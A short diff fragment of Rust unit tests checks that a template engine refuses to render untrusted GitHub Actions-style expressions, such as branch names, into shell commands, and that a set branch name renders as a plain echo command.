+            "echo ${{ github.head_ref }}",
+            "echo ${{ env.BRANCH }}",
+            "echo ${{ format('a{0}', env.BRANCH) }}",
+        ] {
+            let template = Template::parse(raw).unwrap();
+            assert!(template.render_command(&ctx).is_err(), "{raw}");
+        }
+        ctx.set_github("head_ref", "feature/demo-1.2");
+        let command = Template::parse("echo ${{ github.head_ref }}").unwrap();
+        assert_eq!(
+            command.render_command(&ctx).unwrap(),
+            "echo feature/demo-1.2"
+        );
     }
 
     #[test]
